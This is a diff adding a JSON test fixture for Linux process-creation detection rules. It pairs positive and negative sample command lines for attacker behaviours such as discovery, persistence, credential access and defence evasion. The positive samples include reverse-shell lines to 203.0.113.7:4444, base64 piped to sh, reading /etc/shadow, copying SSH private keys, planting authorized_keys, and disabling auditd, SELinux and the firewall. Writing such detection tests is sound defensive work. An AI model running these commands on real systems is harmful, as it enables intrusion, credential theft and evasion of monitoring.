@@ -1,0 +1,608 @@
+{
+ "logsource": {
+  "category": "process_creation",
+  "product": "linux"
+ },
+ "rules": {
+  "ap-lnx-001": {
+   "negative": [
+    {
+     "CommandLine": "cat /etc/hostname",
+     "Image": "/usr/bin/cat",
+     "ParentImage": "/bin/bash",
+     "User": "u-0042"
+    },
+    {
+     "CommandLine": "getent hosts intranet.example",
+     "Image": "/usr/bin/getent",
+     "ParentImage": "/bin/bash",
+     "User": "u-0042"
+    }
+   ],
+   "positive": [
+    {
+     "CommandLine": "cat /etc/passwd",
+     "Image": "/usr/bin/cat",
+     "ParentImage": "/bin/bash",
+     "User": "u-0042"
+    },
+    {
+     "CommandLine": "getent passwd",
+     "Image": "/usr/bin/getent",
+     "ParentImage": "/bin/bash",
+     "User": "u-0042"
+    }
+   ]
+  },
+  "ap-lnx-002": {
+   "negative": [
+    {
+     "CommandLine": "whoami",
+     "Image": "/usr/bin/whoami",
+     "ParentImage": "/bin/bash",
+     "User": "u-0042"
+    }
+   ],
+   "positive": [
+    {
+     "CommandLine": "whoami",
+     "Image": "/usr/bin/whoami",
+     "ParentImage": "/opt/agent/bin/agent-runner",
+     "User": "u-0042"
+    },
+    {
+     "CommandLine": "id",
+     "Image": "/usr/bin/id",
+     "ParentImage": "/usr/sbin/nginx",
+     "User": "u-0042"
+    }
+   ]
+  },
+  "ap-lnx-003": {
+   "negative": [
+    {
+     "CommandLine": "uname -r",
+     "Image": "/usr/bin/uname",
+     "ParentImage": "/bin/bash",
+     "User": "u-0042"
+    }
+   ],
+   "positive": [
+    {
+     "CommandLine": "uname -a",
+     "Image": "/usr/bin/uname",
+     "ParentImage": "/bin/bash",
+     "User": "u-0042"
+    },
+    {
+     "CommandLine": "cat /etc/os-release",
+     "Image": "/usr/bin/cat",
+     "ParentImage": "/bin/bash",
+     "User": "u-0042"
+    }
+   ]
+  },
+  "ap-lnx-004": {
+   "negative": [
+    {
+     "CommandLine": "ip -V",
+     "Image": "/usr/sbin/ip",
+     "ParentImage": "/bin/bash",
+     "User": "u-0042"
+    },
+    {
+     "CommandLine": "ping -c 1 intranet.example",
+     "Image": "/usr/bin/ping",
+     "ParentImage": "/bin/bash",
+     "User": "u-0042"
+    }
+   ],
+   "positive": [
+    {
+     "CommandLine": "ip addr show",
+     "Image": "/usr/sbin/ip",
+     "ParentImage": "/bin/bash",
+     "User": "u-0042"
+    },
+    {
+     "CommandLine": "ifconfig -a",
+     "Image": "/sbin/ifconfig",
+     "ParentImage": "/bin/bash",
+     "User": "u-0042"
+    }
+   ]
+  },
+  "ap-lnx-005": {
+   "negative": [
+    {
+     "CommandLine": "ss -s",
+     "Image": "/usr/bin/ss",
+     "ParentImage": "/bin/bash",
+     "User": "u-0042"
+    }
+   ],
+   "positive": [
+    {
+     "CommandLine": "ss -tunap",
+     "Image": "/usr/bin/ss",
+     "ParentImage": "/bin/bash",
+     "User": "u-0042"
+    },
+    {
+     "CommandLine": "netstat -antp",
+     "Image": "/bin/netstat",
+     "ParentImage": "/bin/bash",
+     "User": "u-0042"
+    }
+   ]
+  },
+  "ap-lnx-006": {
+   "negative": [
+    {
+     "CommandLine": "ps aux",
+     "Image": "/usr/bin/ps",
+     "ParentImage": "/usr/sbin/collectd",
+     "User": "u-0042"
+    },
+    {
+     "CommandLine": "ps -p 1234",
+     "Image": "/usr/bin/ps",
+     "ParentImage": "/bin/bash",
+     "User": "u-0042"
+    }
+   ],
+   "positive": [
+    {
+     "CommandLine": "ps aux",
+     "Image": "/usr/bin/ps",
+     "ParentImage": "/bin/bash",
+     "User": "u-0042"
+    }
+   ]
+  },
+  "ap-lnx-007": {
+   "negative": [
+    {
+     "CommandLine": "crontab -l",
+     "Image": "/usr/bin/crontab",
+     "ParentImage": "/bin/bash",
+     "User": "u-0042"
+    }
+   ],
+   "positive": [
+    {
+     "CommandLine": "crontab /tmp/job.txt",
+     "Image": "/usr/bin/crontab",
+     "ParentImage": "/bin/bash",
+     "User": "u-0042"
+    },
+    {
+     "CommandLine": "crontab -",
+     "Image": "/usr/bin/crontab",
+     "ParentImage": "/bin/bash",
+     "User": "u-0042"
+    }
+   ]
+  },
+  "ap-lnx-008": {
+   "negative": [
+    {
+     "CommandLine": "systemctl status nginx",
+     "Image": "/usr/bin/systemctl",
+     "ParentImage": "/bin/bash",
+     "User": "u-0042"
+    },
+    {
+     "CommandLine": "systemctl enable nginx",
+     "Image": "/usr/bin/systemctl",
+     "ParentImage": "/bin/bash",
+     "User": "u-0042"
+    }
+   ],
+   "positive": [
+    {
+     "CommandLine": "systemctl enable --now lab-helper.service",
+     "Image": "/usr/bin/systemctl",
+     "ParentImage": "/bin/bash",
+     "User": "u-0042"
+    },
+    {
+     "CommandLine": "cp lab-helper.service /etc/systemd/system/lab-helper.service",
+     "Image": "/usr/bin/cp",
+     "ParentImage": "/bin/bash",
+     "User": "u-0042"
+    }
+   ]
+  },
+  "ap-lnx-009": {
+   "negative": [
+    {
+     "CommandLine": "useradd --help",
+     "Image": "/usr/sbin/useradd",
+     "ParentImage": "/bin/bash",
+     "User": "u-0042"
+    }
+   ],
+   "positive": [
+    {
+     "CommandLine": "useradd -m labuser",
+     "Image": "/usr/sbin/useradd",
+     "ParentImage": "/bin/bash",
+     "User": "u-0042"
+    }
+   ]
+  },
+  "ap-lnx-010": {
+   "negative": [
+    {
+     "CommandLine": "cat /home/u/.ssh/authorized_keys",
+     "Image": "/usr/bin/cat",
+     "ParentImage": "/bin/bash",
+     "User": "u-0042"
+    }
+   ],
+   "positive": [
+    {
+     "CommandLine": "tee -a /home/u/.ssh/authorized_keys",
+     "Image": "/usr/bin/tee",
+     "ParentImage": "/bin/bash",
+     "User": "u-0042"
+    },
+    {
+     "CommandLine": "bash -c echo lab-key >> /root/.ssh/authorized_keys",
+     "Image": "/bin/bash",
+     "ParentImage": "/bin/bash",
+     "User": "u-0042"
+    }
+   ]
+  },
+  "ap-lnx-011": {
+   "negative": [
+    {
+     "CommandLine": "wc -l /home/u/.bash_history",
+     "Image": "/usr/bin/wc",
+     "ParentImage": "/bin/bash",
+     "User": "u-0042"
+    },
+    {
+     "CommandLine": "bash -c history",
+     "Image": "/bin/bash",
+     "ParentImage": "/bin/bash",
+     "User": "u-0042"
+    }
+   ],
+   "positive": [
+    {
+     "CommandLine": "bash -c history -c",
+     "Image": "/bin/bash",
+     "ParentImage": "/bin/bash",
+     "User": "u-0042"
+    },
+    {
+     "CommandLine": "ln -sf /dev/null /home/u/.bash_history",
+     "Image": "/usr/bin/ln",
+     "ParentImage": "/bin/bash",
+     "User": "u-0042"
+    }
+   ]
+  },
+  "ap-lnx-012": {
+   "negative": [
+    {
+     "CommandLine": "shred --version",
+     "Image": "/usr/bin/shred",
+     "ParentImage": "/bin/bash",
+     "User": "u-0042"
+    },
+    {
+     "CommandLine": "rm /tmp/build.log",
+     "Image": "/usr/bin/rm",
+     "ParentImage": "/bin/bash",
+     "User": "u-0042"
+    }
+   ],
+   "positive": [
+    {
+     "CommandLine": "shred -zu /tmp/notes.txt",
+     "Image": "/usr/bin/shred",
+     "ParentImage": "/bin/bash",
+     "User": "u-0042"
+    }
+   ]
+  },
+  "ap-lnx-013": {
+   "negative": [
+    {
+     "CommandLine": "chmod 777 /opt/build/cache",
+     "Image": "/usr/bin/chmod",
+     "ParentImage": "/bin/bash",
+     "User": "u-0042"
+    },
+    {
+     "CommandLine": "chmod 644 /etc/lab.conf",
+     "Image": "/usr/bin/chmod",
+     "ParentImage": "/bin/bash",
+     "User": "u-0042"
+    }
+   ],
+   "positive": [
+    {
+     "CommandLine": "chmod 777 /etc/lab.conf",
+     "Image": "/usr/bin/chmod",
+     "ParentImage": "/bin/bash",
+     "User": "u-0042"
+    }
+   ]
+  },
+  "ap-lnx-014": {
+   "negative": [
+    {
+     "CommandLine": "chmod 0644 /opt/lab/helper",
+     "Image": "/usr/bin/chmod",
+     "ParentImage": "/bin/bash",
+     "User": "u-0042"
+    },
+    {
+     "CommandLine": "chmod 755 /opt/lab/helper",
+     "Image": "/usr/bin/chmod",
+     "ParentImage": "/bin/bash",
+     "User": "u-0042"
+    }
+   ],
+   "positive": [
+    {
+     "CommandLine": "chmod u+s /opt/lab/helper",
+     "Image": "/usr/bin/chmod",
+     "ParentImage": "/bin/bash",
+     "User": "u-0042"
+    },
+    {
+     "CommandLine": "chmod 4755 /opt/lab/helper",
+     "Image": "/usr/bin/chmod",
+     "ParentImage": "/bin/bash",
+     "User": "u-0042"
+    }
+   ]
+  },
+  "ap-lnx-015": {
+   "negative": [
+    {
+     "CommandLine": "base64 -d cert.b64 > cert.pem",
+     "Image": "/usr/bin/base64",
+     "ParentImage": "/bin/bash",
+     "User": "u-0042"
+    }
+   ],
+   "positive": [
+    {
+     "CommandLine": "bash -c echo aGVsbG8= | base64 -d | sh",
+     "Image": "/bin/bash",
+     "ParentImage": "/bin/bash",
+     "User": "u-0042"
+    }
+   ]
+  },
+  "ap-lnx-016": {
+   "negative": [
+    {
+     "CommandLine": "bash -c echo ZWNobyBoZWxsbyB3b3JsZCBmcm9tIHRoZSBidWlsZA== | base64 -d",
+     "Image": "/bin/bash",
+     "ParentImage": "/bin/bash",
+     "User": "u-0042"
+    }
+   ],
+   "positive": [
+    {
+     "CommandLine": "bash -c echo Y2F0IC9ldGMvc2hhZG93 | base64 -d",
+     "Image": "/bin/bash",
+     "ParentImage": "/bin/bash",
+     "User": "u-0042"
+    }
+   ]
+  },
+  "ap-lnx-017": {
+   "negative": [
+    {
+     "CommandLine": "curl -o /home/u/report.pdf http://intranet.example/report.pdf",
+     "Image": "/usr/bin/curl",
+     "ParentImage": "/bin/bash",
+     "User": "u-0042"
+    }
+   ],
+   "positive": [
+    {
+     "CommandLine": "curl -o /tmp/tool.bin http://downloads.example/tool.bin",
+     "Image": "/usr/bin/curl",
+     "ParentImage": "/bin/bash",
+     "User": "u-0042"
+    },
+    {
+     "CommandLine": "wget -O /dev/shm/x http://downloads.example/x",
+     "Image": "/usr/bin/wget",
+     "ParentImage": "/bin/bash",
+     "User": "u-0042"
+    }
+   ]
+  },
+  "ap-lnx-018": {
+   "negative": [
+    {
+     "CommandLine": "nc -z intranet.example 443",
+     "Image": "/usr/bin/nc",
+     "ParentImage": "/bin/bash",
+     "User": "u-0042"
+    }
+   ],
+   "positive": [
+    {
+     "CommandLine": "bash -c exec 5<>/dev/tcp/203.0.113.7/4444",
+     "Image": "/bin/bash",
+     "ParentImage": "/bin/bash",
+     "User": "u-0042"
+    },
+    {
+     "CommandLine": "ncat 203.0.113.7 4444 -e /bin/sh",
+     "Image": "/usr/bin/ncat",
+     "ParentImage": "/bin/bash",
+     "User": "u-0042"
+    }
+   ]
+  },
+  "ap-lnx-019": {
+   "negative": [
+    {
+     "CommandLine": "bash",
+     "Image": "/bin/bash",
+     "ParentImage": "/usr/sbin/sshd",
+     "User": "u-0042"
+    }
+   ],
+   "positive": [
+    {
+     "CommandLine": "sh -c uname -a",
+     "Image": "/bin/sh",
+     "ParentImage": "/opt/agent/bin/agent-runner",
+     "User": "svc-helpdesk-bot"
+    }
+   ]
+  },
+  "ap-lnx-020": {
+   "negative": [
+    {
+     "CommandLine": "unix_chkpwd /etc/shadow",
+     "Image": "/usr/sbin/unix_chkpwd",
+     "ParentImage": "/bin/bash",
+     "User": "u-0042"
+    },
+    {
+     "CommandLine": "cat /etc/hosts",
+     "Image": "/usr/bin/cat",
+     "ParentImage": "/bin/bash",
+     "User": "u-0042"
+    }
+   ],
+   "positive": [
+    {
+     "CommandLine": "cat /etc/shadow",
+     "Image": "/usr/bin/cat",
+     "ParentImage": "/bin/bash",
+     "User": "u-0042"
+    }
+   ]
+  },
+  "ap-lnx-021": {
+   "negative": [
+    {
+     "CommandLine": "systemctl stop nginx",
+     "Image": "/usr/bin/systemctl",
+     "ParentImage": "/bin/bash",
+     "User": "u-0042"
+    },
+    {
+     "CommandLine": "systemctl status auditd",
+     "Image": "/usr/bin/systemctl",
+     "ParentImage": "/bin/bash",
+     "User": "u-0042"
+    },
+    {
+     "CommandLine": "setenforce 1",
+     "Image": "/usr/sbin/setenforce",
+     "ParentImage": "/bin/bash",
+     "User": "u-0042"
+    }
+   ],
+   "positive": [
+    {
+     "CommandLine": "systemctl stop auditd",
+     "Image": "/usr/bin/systemctl",
+     "ParentImage": "/bin/bash",
+     "User": "u-0042"
+    },
+    {
+     "CommandLine": "setenforce 0",
+     "Image": "/usr/sbin/setenforce",
+     "ParentImage": "/bin/bash",
+     "User": "u-0042"
+    },
+    {
+     "CommandLine": "ufw disable",
+     "Image": "/usr/sbin/ufw",
+     "ParentImage": "/bin/bash",
+     "User": "u-0042"
+    }
+   ]
+  },
+  "ap-lnx-022": {
+   "negative": [
+    {
+     "CommandLine": "nmap -sV 192.0.2.0/24",
+     "Image": "/usr/bin/nmap",
+     "ParentImage": "/bin/bash",
+     "User": "svc-vulnscan"
+    }
+   ],
+   "positive": [
+    {
+     "CommandLine": "nmap -sV 192.0.2.0/24",
+     "Image": "/usr/bin/nmap",
+     "ParentImage": "/bin/bash",
+     "User": "u-0042"
+    }
+   ]
+  },
+  "ap-lnx-023": {
+   "negative": [
+    {
+     "CommandLine": "find /var/log -name app.log",
+     "Image": "/usr/bin/find",
+     "ParentImage": "/bin/bash",
+     "User": "u-0042"
+    },
+    {
+     "CommandLine": "cp /home/u/.ssh/config /tmp/c",
+     "Image": "/usr/bin/cp",
+     "ParentImage": "/bin/bash",
+     "User": "u-0042"
+    }
+   ],
+   "positive": [
+    {
+     "CommandLine": "find / -name id_rsa",
+     "Image": "/usr/bin/find",
+     "ParentImage": "/bin/bash",
+     "User": "u-0042"
+    },
+    {
+     "CommandLine": "cp /home/u/.ssh/id_ed25519 /tmp/k",
+     "Image": "/usr/bin/cp",
+     "ParentImage": "/bin/bash",
+     "User": "u-0042"
+    }
+   ]
+  },
+  "ap-lnx-024": {
+   "negative": [
+    {
+     "CommandLine": "tar czf /backup/app.tgz /opt/app",
+     "Image": "/usr/bin/tar",
+     "ParentImage": "/bin/bash",
+     "User": "u-0042"
+    },
+    {
+     "CommandLine": "tar czf /tmp/app.tgz /opt/app",
+     "Image": "/usr/bin/tar",
+     "ParentImage": "/bin/bash",
+     "User": "u-0042"
+    }
+   ],
+   "positive": [
+    {
+     "CommandLine": "tar czf /tmp/h.tgz /home/u",
+     "Image": "/usr/bin/tar",
+     "ParentImage": "/bin/bash",
+     "User": "u-0042"
+    }
+   ]
+  }
+ }
+}
